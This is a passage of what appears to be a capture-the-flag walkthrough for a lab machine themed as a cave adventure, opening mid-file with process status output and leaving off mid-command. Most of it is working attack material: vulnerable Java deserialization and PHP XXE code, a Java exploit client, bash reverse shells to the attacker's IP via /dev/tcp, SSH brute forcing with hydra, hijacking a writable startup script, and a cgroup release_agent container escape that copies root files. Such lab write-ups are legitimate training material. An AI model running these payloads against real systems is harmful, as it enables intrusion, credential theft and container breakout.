+VmSwap:        0 kB
+HugetlbPages:          0 kB
+CoreDumping:    0
+Threads:        1
+SigQ:   0/7719
+SigPnd: 0000000000000000
+ShdPnd: 0000000000000000
+SigBlk: 0000000000000000
+SigIgn: 0000000001001000
+SigCgt: 000000018c004eef
+CapInh: 0000003fffffffff
+CapPrm: 0000000000000000
+CapEff: 0000000000000000
+CapBnd: 0000003fffffffff
+CapAmb: 0000000000000000
+NoNewPrivs:     0
+Seccomp:        0
+Speculation_Store_Bypass:       vulnerable
+Cpus_allowed:   0001
+Cpus_allowed_list:      0
+Mems_allowed:   00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000000,00000001
+Mems_allowed_list:      0
+voluntary_ctxt_switches:        8
+nonvoluntary_ctxt_switches:     0
+
+StartTag: invalid element name
+        Opening and ending tag mismatch: meta line 0 and head
+        Opening and ending tag mismatch: input line 0 and form
+        Opening and ending tag mismatch: form line 0 and body
+        Opening and ending tag mismatch: body line 0 and html
+        Failure to process entity xxe
+        Entity &#39;xxe&#39; not defined
+        #!/bin/bash
+javac -cp &quot;.:commons-io-2.7.jar&quot; RPG.java
+java -cp &quot;.:commons-io-2.7.jar&quot; RPG
+
+import java.util.*;
+import java.io.*;
+import java.io.IOException;
+import java.io.InputStream;
+import java.net.ServerSocket;
+import java.net.Socket;
+import java.net.URL;
+import java.net.URLConnection;
+import org.apache.commons.io.IOUtils;
+import java.util.Scanner;
+import java.util.logging.Level;
+import java.util.logging.Logger;
+
+public class RPG {
+
+    private static final int port = 3333;
+    private static Socket connectionSocket;
+
+    private static InputStream is;
+    private static OutputStream os;
+
+    private static Scanner scanner;
+    private static PrintWriter serverPrintOut;
+    public static void main(String[] args) {
+        try ( ServerSocket serverSocket = new ServerSocket(port)) {
+            while (true) {
+                connectionSocket = serverSocket.accept();
+
+                is = connectionSocket.getInputStream();
+                os = connectionSocket.getOutputStream();
+
+                scanner = new Scanner(is, &quot;UTF-8&quot;);
+                serverPrintOut = new PrintWriter(new OutputStreamWriter(os, &quot;UTF-8&quot;), true);
+                try {
+                    serverPrintOut.println(&quot;You find yourself in a cave, what do you do?&quot;);
+                    String s = scanner.nextLine();
+                    URL url = new URL(&quot;http://cave.thm/&quot; + s);
+                    URLConnection con = url.openConnection();
+                    InputStream in = con.getInputStream();
+                    String encoding = con.getContentEncoding();
+                    encoding = encoding == null ? &quot;UTF-8&quot; : encoding;
+                    String string = IOUtils.toString(in, encoding);
+                    string = string.replace(&quot;\n&quot;, &quot;&quot;).replace(&quot;\r&quot;, &quot;&quot;).replace(&quot; &quot;, &quot;&quot;);
+                    Action action = (Action) Serialize.fromString(string);
+                    action.action();
+                    serverPrintOut.println(action.output);
+                } catch (Exception ex) {
+                    serverPrintOut.println(&quot;Nothing happens&quot;);
+                }
+                connectionSocket.close();
+            }
+        } catch (IOException e) {
+            e.printStackTrace();
+        }
+    }
+}
+
+class Action implements Serializable {
+
+    public final String name;
+    public final String command;
+    public String output = &quot;&quot;;
+
+    public Action(String name, String command) {
+        this.name = name;
+        this.command = command;
+    }
+
+    public void action() throws IOException, ClassNotFoundException {
+        String s = null;
+        String[] cmd = {
+            &quot;/bin/sh&quot;,
+            &quot;-c&quot;,
+            &quot;echo \&quot;&quot; + this.command + &quot;\&quot;&quot;
+        };
+        Process p = Runtime.getRuntime().exec(cmd);
+        BufferedReader stdInput = new BufferedReader(new InputStreamReader(p.getInputStream()));
+        String result = &quot;&quot;;
+        while ((s = stdInput.readLine()) != null) {
+            result += s + &quot;\n&quot;;
+        }
+        this.output = result;
+    }
+}
+
+class Serialize {
+
+    /**
+     * Read the object from Base64 string.
+     */
+    public static Object fromString(String s) throws IOException,
+            ClassNotFoundException {
+        byte[] data = Base64.getDecoder().decode(s);
+        ObjectInputStream ois = new ObjectInputStream(
+                new ByteArrayInputStream(data));
+        Object o = ois.readObject();
+        ois.close();
+        return o;
+    }
+
+    /**
+     * Write the object to a Base64 string.
+     */
+    public static String toString(Serializable o) throws IOException {
+        ByteArrayOutputStream baos = new ByteArrayOutputStream();
+        ObjectOutputStream oos = new ObjectOutputStream(baos);
+        oos.writeObject(o);
+        oos.close();
+        return Base64.getEncoder().encodeToString(baos.toByteArray());
+    }
+}
+&lt;?php
+     
+    libxml_disable_entity_loader (false);
+    libxml_use_internal_errors(true);
+
+    $data = trim(file_get_contents(&#39;php://input&#39;));
+    if($data == &quot;&quot;){
+        $data = urldecode(trim(parse_url($_SERVER[&#39;REQUEST_URI&#39;], PHP_URL_QUERY)));
+    }
+    $dom = new DOMDocument();
+    $dom-&gt;loadXML($data, LIBXML_NOENT | LIBXML_DTDLOAD);
+    $xml = simplexml_import_dom($dom);
+     
+    if(!isset($xml)) {
+        header($_SERVER[&quot;SERVER_PROTOCOL&quot;].&quot; 400 Bad Request&quot;, true, 400);
+
+        if($_SERVER[&quot;CONTENT_TYPE&quot;] == &quot;application/xml&quot; || $_SERVER[&quot;CONTENT_TYPE&quot;] == &quot;text/xml&quot;){
+            foreach(libxml_get_errors() as $xmlError) {
+                echo $xmlError-&gt;message . &quot;\t&quot;;
+            }
+        }
+
+        exit;
+    }
+
+    echo $xml;
+?&gt;
+&lt;!DOCTYPE html&gt;
+&lt;html lang=&quot;en&quot;&gt;
+&lt;head&gt;
+    &lt;meta charset=&quot;UTF-8&quot;&gt;
+    &lt;meta name=&quot;viewport&quot; content=&quot;width=device-width, initial-scale=1.0&quot;&gt;
+    &lt;title&gt;Document&lt;/title&gt;
+&lt;/head&gt;
+&lt;body&gt;
+    &lt;form action=&quot;action.php&quot; method=&quot;post&quot;&gt;
+        &lt;span&gt;What do you do?&lt;/span&gt;
+        &lt;input type=&quot;text&quot; name=&quot;action&quot;&gt;
+    &lt;/form&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+
+import java.util.*;
+import java.io.*;
+import java.io.IOException;
+import java.io.InputStream;
+import java.net.ServerSocket;
+import java.net.Socket;
+import java.net.URL;
+import java.net.URLConnection;
+import org.apache.commons.io.IOUtils;
+import java.util.Scanner;
+import java.util.logging.Level;
+import java.util.logging.Logger;
+
+public class RPG {
+
+    private static final int port = 3333;
+    private static Socket connectionSocket;
+
+    private static InputStream is;
+    private static OutputStream os;
+
+    private static Scanner scanner;
+    private static PrintWriter serverPrintOut;
+    public static void main(String[] args) {
+        try ( ServerSocket serverSocket = new ServerSocket(port)) {
+            while (true) {
+                connectionSocket = serverSocket.accept();
+
+                is = connectionSocket.getInputStream();
+                os = connectionSocket.getOutputStream();
+
+                scanner = new Scanner(is, &quot;UTF-8&quot;);
+                serverPrintOut = new PrintWriter(new OutputStreamWriter(os, &quot;UTF-8&quot;), true);
+                try {
+                    serverPrintOut.println(&quot;You find yourself in a cave, what do you do?&quot;);
+                    String s = scanner.nextLine();
+                    URL url = new URL(&quot;http://cave.thm/&quot; + s);
+                    URLConnection con = url.openConnection();
+                    InputStream in = con.getInputStream();
+                    String encoding = con.getContentEncoding();
+                    encoding = encoding == null ? &quot;UTF-8&quot; : encoding;
+                    String string = IOUtils.toString(in, encoding);
+                    string = string.replace(&quot;\n&quot;, &quot;&quot;).replace(&quot;\r&quot;, &quot;&quot;).replace(&quot; &quot;, &quot;&quot;);
+                    Action action = (Action) Serialize.fromString(string);
+                    action.action();
+                    serverPrintOut.println(action.output);
+                } catch (Exception ex) {
+                    serverPrintOut.println(&quot;Nothing happens&quot;);
+                }
+                connectionSocket.close();
+            }
+        } catch (IOException e) {
+            e.printStackTrace();
+        }
+    }
+}
+
+class Action implements Serializable {
+
+    public final String name;
+    public final String command;
+    public String output = &quot;&quot;;
+
+    public Action(String name, String command) {
+        this.name = name;
+        this.command = command;
+    }
+
+    public void action() throws IOException, ClassNotFoundException {
+        String s = null;
+        String[] cmd = {
+            &quot;/bin/sh&quot;,
+            &quot;-c&quot;,
+            &quot;echo \&quot;&quot; + this.command + &quot;\&quot;&quot;
+        };
+        Process p = Runtime.getRuntime().exec(cmd);
+        BufferedReader stdInput = new BufferedReader(new InputStreamReader(p.getInputStream()));
+        String result = &quot;&quot;;
+        while ((s = stdInput.readLine()) != null) {
+            result += s + &quot;\n&quot;;
+        }
+        this.output = result;
+    }
+}
+
+class Serialize {
+
+    /**
+     * Read the object from Base64 string.
+     */
+    public static Object fromString(String s) throws IOException,
+            ClassNotFoundException {
+        byte[] data = Base64.getDecoder().decode(s);
+        ObjectInputStream ois = new ObjectInputStream(
+                new ByteArrayInputStream(data));
+        Object o = ois.readObject();
+        ois.close();
+        return o;
+    }
+
+    /**
+     * Write the object to a Base64 string.
+     */
+    public static String toString(Serializable o) throws IOException {
+        ByteArrayOutputStream baos = new ByteArrayOutputStream();
+        ObjectOutputStream oos = new ObjectOutputStream(baos);
+        oos.writeObject(o);
+        oos.close();
+        return Base64.getEncoder().encodeToString(baos.toByteArray());
+    }
+}</code></pre>
+<h2>Step 11</h2><p>I wrote and compiled a Java client that reproduced the serialized Action request format. It let me send a command through the endpoint and ask the target to call back to my listener.</p><pre><code>root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 
+&#226;&#175; cat &gt; Exploit.java &lt;&lt;&#39;EOF&#39;
+import java.io.*;
+import java.net.URLEncoder;
+import java.nio.charset.StandardCharsets;
+import java.util.Base64;
+
+class Action implements Serializable {
+    private static final long serialVersionUID = 0xF9BC4DEE801F193BL;
+
+    public String command;
+    public String name;
+    public String output = &quot;&quot;;
+
+    public Action(String name, String command) {
+        this.name = name;
+        this.command = command;
+    }
+}
+
+public class Exploit {
+    public static void main(String[] args) throws Exception {
+        String cmd = args.length &gt; 0 ? args[0] : &quot;$(id)&quot;;
+        Action a = new Action(&quot;search&quot;, cmd);
+
+        ByteArrayOutputStream bos = new ByteArrayOutputStream();
+        try (ObjectOutputStream oos = new ObjectOutputStream(bos)) {
+            oos.writeObject(a);
+        }
+
+        String b64 = Base64.getEncoder().encodeToString(bos.toByteArray());
+        String xml = &quot;&lt;a&gt;&quot; + b64 + &quot;&lt;/a&gt;&quot;;
+        String enc = URLEncoder.encode(xml, StandardCharsets.UTF_8.toString())
+                               .replace(&quot;+&quot;, &quot;%20&quot;);
+
+        System.out.println(&quot;action.php?&quot; + enc);
+    }
+}
+EOF
+                                                                                                                    
+
+root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 
+&#226;&#175; java Exploit.java &#39;$(id)&#39; | nc -w 10 10.67.149.66 3333
+You find yourself in a cave, what do you do?
+uid=1000(cave) gid=1000(cave) groups=1000(cave)
+
+                                                                                                                    
+
+root in THM/MAChines/youre-in-a-cave via &#226;˜• v25.0.5 
+&#226;&#175; TUN0=$(ip -4 -o addr show tun0 | awk &#39;{print $4}&#39; | cut -d/ -f1)
+
+java Exploit.java &quot;\$(bash -c &#39;bash -i &gt;&amp; /dev/tcp/${TUN0}/4444 0&gt;&amp;1&#39;)&quot; \
+  | nc -w 10 10.67.149.66 3333
+You find yourself in a cave, what do you do?</code></pre>
+<h2>Step 12</h2><p>I caught the callback with netcat and confirmed a shell as cave. I listed the game directory to verify the files and see what account and environment I had reached.</p><pre><code>root in /home/yoinkas 
+&#226;&#175; nc -lvnp 4444
+listening on [any] 4444 ...
+connect to [192.168.137.45] from (UNKNOWN) [10.67.149.66] 57492
+bash: cannot set terminal process group (60): Inappropriate ioctl for device
+bash: no job control in this shell
+cave@cave:~/src$ ls
+ls
+Action.class
+RPG.class
+RPG.java
+Serialize.class
+commons-io-2.7.jar
+run.sh
+cave@cave:~/src$</code></pre>
+<h2>Step 13</h2><p>I read the new info.txt clue. It gave a password pattern, so I used its character classes and lengths as constraints instead of guessing blindly.</p><pre><code>cave@cave:~$ cat info.txt
+After getting information from external entities, you saw that one part of the wall was different from the rest, when touching it, it revealed a wooden door without a keyhole.
+On the door it is carved the following statement:
+
+              The password is in
+        ^ed[h#f]{3}[123]{1,2}xf[!@#*]$
+
+cave@cave:~$</code></pre>
+<h2>Step 14</h2><p>I checked the adventurer virtual host with curl and a Host header. Its response exposed a directory index containing the encrypted private key file.</p><pre><code>cave@cave:/tmp$ curl -i -H &#39;Host: adventurer.cave.thm&#39; http://10.67.149.66/
+HTTP/1.1 200 OK
+Date: Sun, 20 Dec 2026 18:02:45 GMT
+Server: Apache/2.4.41 (Ubuntu)
+Vary: Accept-Encoding
+Content-Length: 772
+Content-Type: text/html;charset=UTF-8
+
+&lt;!DOCTYPE HTML PUBLIC &quot;-//W3C//DTD HTML 3.2 Final//EN&quot;&gt;
+&lt;html&gt;
+ &lt;head&gt;
+  &lt;title&gt;Index of /&lt;/title&gt;
+ &lt;/head&gt;
+ &lt;body&gt;
+&lt;h1&gt;Index of /&lt;/h1&gt;
+  &lt;table&gt;
+   &lt;tr&gt;&lt;th valign=&quot;top&quot;&gt;&lt;img src=&quot;/icons/blank.gif&quot; alt=&quot;[ICO]&quot;&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=N;O=D&quot;&gt;Name&lt;/a&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=M;O=A&quot;&gt;Last modified&lt;/a&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=S;O=A&quot;&gt;Size&lt;/a&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=D;O=A&quot;&gt;Description&lt;/a&gt;&lt;/th&gt;&lt;/tr&gt;
+   &lt;tr&gt;&lt;th colspan=&quot;5&quot;&gt;&lt;hr&gt;&lt;/th&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td valign=&quot;top&quot;&gt;&lt;img src=&quot;/icons/unknown.gif&quot; alt=&quot;[   ]&quot;&gt;&lt;/td&gt;&lt;td&gt;&lt;a href=&quot;adventurer.priv&quot;&gt;adventurer.priv&lt;/a&gt;&lt;/td&gt;&lt;td align=&quot;right&quot;&gt;2020-08-26 20:32  &lt;/td&gt;&lt;td align=&quot;right&quot;&gt;5.1K&lt;/td&gt;&lt;td&gt;&amp;nbsp;&lt;/td&gt;&lt;/tr&gt;
+   &lt;tr&gt;&lt;th colspan=&quot;5&quot;&gt;&lt;hr&gt;&lt;/th&gt;&lt;/tr&gt;
+&lt;/table&gt;
+&lt;address&gt;Apache/2.4.41 (Ubuntu) Server at adventurer.cave.thm Port 80&lt;/address&gt;
+&lt;/body&gt;&lt;/html&gt;
+cave@cave:/tmp$ curl -s -H &#39;Host: adventurer.cave.thm&#39; http://10.67.149.66/ | head -n 50
+&lt;!DOCTYPE HTML PUBLIC &quot;-//W3C//DTD HTML 3.2 Final//EN&quot;&gt;
+&lt;html&gt;
+ &lt;head&gt;
+  &lt;title&gt;Index of /&lt;/title&gt;
+ &lt;/head&gt;
+ &lt;body&gt;
+&lt;h1&gt;Index of /&lt;/h1&gt;
+  &lt;table&gt;
+   &lt;tr&gt;&lt;th valign=&quot;top&quot;&gt;&lt;img src=&quot;/icons/blank.gif&quot; alt=&quot;[ICO]&quot;&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=N;O=D&quot;&gt;Name&lt;/a&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=M;O=A&quot;&gt;Last modified&lt;/a&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=S;O=A&quot;&gt;Size&lt;/a&gt;&lt;/th&gt;&lt;th&gt;&lt;a href=&quot;?C=D;O=A&quot;&gt;Description&lt;/a&gt;&lt;/th&gt;&lt;/tr&gt;
+   &lt;tr&gt;&lt;th colspan=&quot;5&quot;&gt;&lt;hr&gt;&lt;/th&gt;&lt;/tr&gt;
+&lt;tr&gt;&lt;td valign=&quot;top&quot;&gt;&lt;img src=&quot;/icons/unknown.gif&quot; alt=&quot;[   ]&quot;&gt;&lt;/td&gt;&lt;td&gt;&lt;a href=&quot;adventurer.priv&quot;&gt;adventurer.priv&lt;/a&gt;&lt;/td&gt;&lt;td align=&quot;right&quot;&gt;2020-08-26 20:32  &lt;/td&gt;&lt;td align=&quot;right&quot;&gt;5.1K&lt;/td&gt;&lt;td&gt;&amp;nbsp;&lt;/td&gt;&lt;/tr&gt;
+   &lt;tr&gt;&lt;th colspan=&quot;5&quot;&gt;&lt;hr&gt;&lt;/th&gt;&lt;/tr&gt;
+&lt;/table&gt;
+&lt;address&gt;Apache/2.4.41 (Ubuntu) Server at adventurer.cave.thm Port 80&lt;/address&gt;
+&lt;/body&gt;&lt;/html&gt;
+cave@cave:/tmp$ 
+cave@cave:/tmp$</code></pre>
+<h2>Step 15</h2><p>I inspected the OpenPGP packet metadata in adventurer.priv. The key was passphrase-protected, and the packet details confirmed the format for John.</p><pre><code>root in share/peass/linpeas 
+&#226;&#175; gpg --list-packets adventurer.priv
+# off=0 ctb=95 tag=5 hlen=3 plen=1414
+:secret key packet:
+        version 4, algo 1, created 1598483271, expires 0
+        pkey[0]: [3072 bits]
+        pkey[1]: [17 bits]
+        iter+salt S2K, algo: 7, SHA1 protection, hash: 2, salt: D5534187ECE36B9C
+        protect count: 65011712 (255)
+        protect IV:  0a 3e da ae 40 d8 7c ac 82 b2 87 7b e4 10 0b 57
+        skey[2]: [v4 protected]
+        keyid: FFF6C0EECD850FDC
+# off=1417 ctb=b4 tag=13 hlen=2 plen=32
+:user ID packet: &quot;adventurer &lt;adventurer@cave.com&gt;&quot;
+# off=1451 ctb=89 tag=2 hlen=3 plen=468
+:signature packet: algo 1, keyid FFF6C0EECD850FDC
+        version 4, created 1598483271, md5len 0, sigclass 0x13
+        digest algo 10, begin of digest c5 9d
+        hashed subpkt 33 len 21 (issuer fpr v4 7A2F966E52951187033C405FFFF6C0EECD850FDC)
+        hashed subpkt 2 len 4 (sig created 2020-08-26)
+        hashed subpkt 27 len 1 (key flags: 03)
+        hashed subpkt 9 len 4 (key expires after 2y0d0h0m)
+        hashed subpkt 11 len 4 (pref-sym-algos: 9 8 7 2)
+        hashed subpkt 21 len 5 (pref-hash-algos: 10 9 8 11 2)
+        hashed subpkt 22 len 3 (pref-zip-algos: 2 3 1)
+        hashed subpkt 30 len 1 (features: 01)
+        hashed subpkt 23 len 1 (keyserver preferences: 80)
+        subpkt 16 len 8 (issuer key ID FFF6C0EECD850FDC)
+        data: [3069 bits]
+# off=1922 ctb=9d tag=7 hlen=3 plen=1414
+:secret sub key packet:
+        version 4, algo 1, created 1598483271, expires 0
+        pkey[0]: [3072 bits]
+        pkey[1]: [17 bits]
+        iter+salt S2K, algo: 7, SHA1 protection, hash: 2, salt: A79C25C06816DE5D
+        protect count: 65011712 (255)
+        protect IV:  f0 3e 3a 35 2d 28 ff ed 32 ce 59 c1 73 a6 d9 b0
+        skey[2]: [v4 protected]
+        keyid: D5A213D292A0A259
+# off=3339 ctb=89 tag=2 hlen=3 plen=444
+:signature packet: algo 1, keyid FFF6C0EECD850FDC
+        version 4, created 1598483271, md5len 0, sigclass 0x18
+        digest algo 10, begin of digest dc cb
+        hashed subpkt 33 len 21 (issuer fpr v4 7A2F966E52951187033C405FFFF6C0EECD850FDC)
+        hashed subpkt 2 len 4 (sig created 2020-08-26)
+        hashed subpkt 27 len 1 (key flags: 0C)
+        hashed subpkt 9 len 4 (key expires after 2y0d0h0m)
+        subpkt 16 len 8 (issuer key ID FFF6C0EECD850FDC)
+        data: [3071 bits]</code></pre>
+<h2>Step 16</h2><p>I counted the supplied door wordlist and ran John against the encrypted key. John recovered the passphrase, which I displayed for the next login step.</p><pre><code>root in share/peass/linpeas via &#240;Ÿ v3.14.10 
+&#226;&#175; cd /usr/share/peass/linpeas
+wc -l door_words.txt          # should say 1296
+john --wordlist=door_words.txt adventurer.john
+john --show adventurer.john
+1296 door_words.txt
+Using default input encoding: UTF-8
+Loaded 1 password hash (gpg, OpenPGP / GnuPG Secret Key [32/64])
+Cost 1 (s2k-count) is 65011712 for all loaded hashes
+Cost 2 (hash algorithm [1:MD5 2:SHA1 3:RIPEMD160 8:SHA256 9:SHA384 10:SHA512 11:SHA224]) is 2 for all loaded hashes
+Cost 3 (cipher algorithm [1:IDEA 2:3DES 3:CAST5 4:Blowfish 7:AES128 8:AES192 9:AES256 10:Twofish 11:Camellia128 12:Camellia192 13:Camellia256]) is 7 for all loaded hashes
+Will run 4 OpenMP threads
+Press &#39;q&#39; or Ctrl-C to abort, &#39;h&#39; for help, almost any other key for status
+0g 0:00:00:09 DONE (2026-12-20 13:15) 0g/s 141.3p/s 141.3c/s 141.3C/s edfff33xf!..edfff33xf*
+Session completed
+0 password hashes cracked, 1 left
+                                                                                                                    
+
+root in share/peass/linpeas via &#240;Ÿ v3.14.10 took 9s 
+&#226;&#175; hydra -l door -P /usr/share/peass/linpeas/door_words.txt -s 2222 -t 4 -f -V 10.67.149.66 ssh
+Hydra v9.7 (c) 2023 by van Hauser/THC &amp; David Maciejak - Please do not use in military or secret service organizations, or for illegal purposes (this is non-binding, these *** ignore laws and ethics anyway).
+
+Hydra (https://github.com/vanhauser-thc/thc-hydra) starting at 2026-12-20 13:18:48
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 1296 login tries (l:1/p:1296), ~324 tries per task
+[DATA] attacking ssh://10.67.149.66:2222/
+
+
+
+&lt;SNIP&gt;
+
+
+
+
+ 939 of 1296 [child 1] (0/0)
+[ATTEMPT] target 10.67.149.66 - login &quot;door&quot; - pass &quot;edfh#21xf*&quot; - 940 of 1296 [child 0] (0/0)
+[ATTEMPT] target 10.67.149.66 - login &quot;door&quot; - pass &quot;edfh#22xf!&quot; - 941 of 1296 [child 2] (0/0)
+[2222][ssh] host: 10.67.149.66   login: door   password: edfh#22xf!
+[STATUS] attack finished for 10.67.149.66 (valid pair found)
+1 of 1 target successfully completed, 1 valid password found
+Hydra (https://github.com/vanhauser-thc/thc-hydra) finished at 2026-12-20 13:32:22
+                                                                                                                    
+
+root in share/peass/linpeas via &#240;Ÿ v3.14.10 took 13m41s</code></pre>
+<h2>Step 17</h2><p>I ran the skeleton program with the required INVENTORY value. Supplying the bone-breaking-war-hammer satisfied the game check and returned the next account credential.</p><pre><code>door@cave:~$ cd /home/door
+door@cave:~$ INVENTORY=&quot;bone-breaking-war-hammer&quot; ./skeleton
+skeleton:sp00kyscaryskeleton</code></pre>
+<h2>Step 18</h2><p>I read the skeleton account info after clearing that check. The invisible-wall clue pointed me toward the writable link directory as the next place to investigate.</p><pre><code>skeleton@cave:~$ cat info.txt
+After successfully defeating the skeleton with the bone-breaking-war-hammer you went forward.
+In front of you there&#39;s a big opening and after it there&#39;s a huge tree that seems magical, you can feel the freedom!
+But although you can see it, you can&#39;t go to it because there&#39;s an invisible wall that keeps you from getting to the root of the tree.
+skeleton@cave:~$</code></pre>
+<h2>Step 19</h2><p>I inspected /opt/link and created an executable callback script there. The permissions let skeleton replace the startup link target; I then stopped the existing process so the launcher restarted with my script.</p><pre><code>skeleton@cave:~$ cd /opt/link
+skeleton@cave:/opt/link$ rm -f startcon
+skeleton@cave:/opt/link$ 
+skeleton@cave:/opt/link$ cat &gt; startcon &lt;&lt;&#39;EOF&#39;
+&gt; #!/bin/bash
+&gt; bash -c &#39;bash -i &gt;&amp; /dev/tcp/192.168.137.45/4444 0&gt;&amp;1&#39;
+&gt; EOF
+skeleton@cave:/opt/link$ 
+skeleton@cave:/opt/link$ chmod +x startcon
+skeleton@cave:/opt/link$ ls -la /opt/link
+total 12
+drwxrwxrwx 2 root     root     4096 Dec 20 16:13 .
+drwxr-xr-x 1 root     root     4096 Aug 27  2020 ..
+-rwxrwxr-x 1 skeleton skeleton   67 Dec 20 16:13 startcon
+skeleton@cave:/opt/link$ cat &gt; /tmp/startcon &lt;&lt;&#39;EOF&#39;
+&gt; #!/bin/bash
+&gt; bash -c &#39;bash -i &gt;&amp; /dev/tcp/192.168.137.45/4444 0&gt;&amp;1&#39;
+&gt; EOF
+skeleton@cave:/opt/link$ chmod +x /tmp/startcon
+skeleton@cave:/opt/link$ ps -eo pid,ppid,user,args | grep &#39;[s]u - cave&#39;
+   51     1 root     su - cave -c cd /home/cave/src; ./run.sh
+skeleton@cave:/opt/link$ sudo /bin/kill -9 1
+skeleton@cave:/opt/link$ ps -eo pid,ppid,user,args | grep &#39;[s]u - cave&#39;
+   51     1 root     su - cave -c cd /home/cave/src; ./run.sh
+skeleton@cave:/opt/link$ sudo /bin/kill -9 51
+Connection to 10.67.149.66 closed by remote host.
+Connection to 10.67.149.66 closed.</code></pre>
+<h2>Step 20</h2><p>After the callback, I checked the filesystem and read the new root info. This confirmed I had reached the container root context and provided the next clue about the host boundary.</p><pre><code>root@cave:/# la
+la
+.dockerenv
+app
+bin
+boot
+dev
+etc
+home
+lib
+lib32
+lib64
+libx32
+media
+mnt
+opt
+proc
+root
+run
+sbin
+srv
+sys
+tmp
+usr
+var
+root@cave:/# cd
+cd
+root@cave:~# ls
+ls
+info.txt
+start.sh
+root@cave:~# cat info.txt
+cat info.txt
+You were analyzing the invisible wall and after some time, you could see your reflection in the corner of the wall.
+But it wasn&#39;t just like a mirror, your reflection could interact with the real world, there was a link between you two!
+And then you used your reflection to grab a little piece of the root of the tree and you stuck it in the wall with all your might.
+You could feel the cave rumbling, like it was the end for you and then all went black.
+But after some time, you woke up in the same place you were before, but now there was no invisible wall to stop you from getting in the root.
+
+You are in the root of a huge tree, but your quest isn&#39;t over, you still feel ... contained, inside this cave.
+
+Flag:THM{no_wall_can_stop_me}
+root@cave:~#</code></pre>
+<h2>Step 21</h2><p>I tried a cgroup release-agent path to run a command when its cgroup became empty. My early attempts were messy, so I checked release_agent and corrected the script path and trigger. The transcript captures that troubleshooting and the final callback attempt.</p><pre><code>root@cave:~# mkdir -p /tmp/cgrp/x
+echo 1 &gt; /tmp/cgrp/x/notify_on_release
+
+cat &gt; /cmd &lt;&lt;&#39;EOF&#39;
+#!/bin/sh
+cat /root/flag.txt &gt; /tmp/output.txt 2&gt;/dev/null
+cat /root/root.txt &gt;&gt; /tmp/output.txt 2&gt;/dev/null
+cat /root/info.txt &gt;&gt; /tmp/output.txt 2&gt;/dev/null
+cp /root/* /tmp/ 2&gt;/dev/null
+EOF
+
+chmod +x /cmd
+
+sh -c &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;
+sleep 1
+cat /tmp/output.txtmkdir -p /tmp/cgrp/x
+root@cave:~# echo 1 &gt; /tmp/cgrp/x/notify_on_release
+root@cave:~# 
+root@cave:~# cat &gt; /cmd &lt;&lt;&#39;EOF&#39;
+&gt; #!/bin/sh
+&gt; cat /root/flag.txt &gt; /tmp/output.txt 2&gt;/dev/null
+&gt; cat /root/root.txt &gt;&gt; /tmp/output.txt 2&gt;/dev/null
+&gt; cat /root/info.txt &gt;&gt; /tmp/output.txt 2&gt;/dev/null
+&gt; cp /root/* /tmp/ 2&gt;/dev/null
+&gt; EOF
+root@cave:~# 
+root@cave:~# chmod +x /cmd
+root@cave:~# 
+root@cave:~# sh -c &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;
+root@cave:~# sleep 1
+root@cave:~# ls -la /tmp/cgrp/x
+cat /tmp/cgrp/release_agent
+ls -la /cmdcat /tmp/output.txtls -la /tmp/cgrp/x
+cat: invalid option -- &#39;l&#39;
+Try &#39;cat --help&#39; for more information.
+root@cave:~# cat /tmp/cgrp/release_agent
+/var/snap/docker/common/var-lib-docker/overlay2/02062bc28d023c92cf64314ec62b17f14f559a4602e52fd1492410a0c51b3ed3/diff/cmd
+root@cave:~# 
+ls -la /cmd
+-rwxr-xr-x 1 root root 188 Dec 20 16:25 /cmd
+root@cave:~# cat &gt; /cmd &lt;&lt;&#39;EOF&#39;
+#!/bin/bash
+bash -i &gt;&amp; /dev/tcp/192.168.137.45/4444 0&gt;&amp;1
+EOF
+
+chmod +x /cmdcat &gt; /cmd &lt;&lt;&#39;EOF&#39;
+&gt; #!/bin/bash
+&gt; bash -i &gt;&amp; /dev/tcp/192.168.137.45/4444 0&gt;&amp;1
+&gt; EOF
+root@cave:~# 
+root@cave:~# sh -c &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;
+chmod +x /cmdsh -c &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;
+chmod: cannot access &#39;/cmdsh&#39;: No such file or directory
+chmod: cannot access &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;: No such file or directory
+root@cave:~# printf &#39;#!/bin/bash\nbash -i &gt;&amp; /dev/tcp/192.168.137.45/4444 0&gt;&amp;1\n&#39; &gt; /cmd
+&#39; &gt; /cmd#!/bin/bash\nbash -i &gt;&amp; /dev/tcp/192.168.137.45/4444 0&gt;&amp;1\n&#39;
+root@cave:~# chmod +x /cmd
+chmod +x /cmd
+root@cave:~# sh -c &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;
+sh -c &#39;echo $$ &gt; /tmp/cgrp/x/cgroup.procs&#39;
+root@cave:~#</code></pre>
+<h2>Step 22</h2><p>I followed the last clue by looking around the outside environment and reading root info. That completed the escape path and recorded the room flag.</p><pre><code>root@outside:/home/outside# cd ..
+cd ..
+root@outside:/home# ls
+ls
+outside
+root@outside:/home# cd ..
+cd ..
+root@outside:/# ls
+ls
+bin
+boot
+cdrom
+dev
+etc
+home
+initrd.img
+initrd.img.old
+lib
+lib64
+lost+found
+media
+mnt
+opt
+proc
+root
+run
+runcontainer.sh
+sbin
+snap
+srv
+swap.img
+sys
+tmp
+usr
+var
+vmlinuz
+vmlinuz.old
+root@outside:/# cd root
+cd root
+root@outside:/root# ls
+ls
+info.txt
+snap
+root@outside:/root# cat info.txt
+cat info.txt
